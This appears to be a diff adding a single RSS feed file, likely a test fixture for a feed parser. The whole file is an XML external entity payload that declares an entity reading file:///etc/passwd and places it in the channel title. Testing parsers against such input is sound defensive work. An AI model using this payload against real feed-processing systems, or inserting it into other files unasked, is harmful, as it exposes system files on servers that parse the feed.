@@ -1,0 +1,1 @@
+<!DOCTYPE x [<!ENTITY a SYSTEM "file:///etc/passwd">]><rss><channel><title>&a;</title></channel></rss>
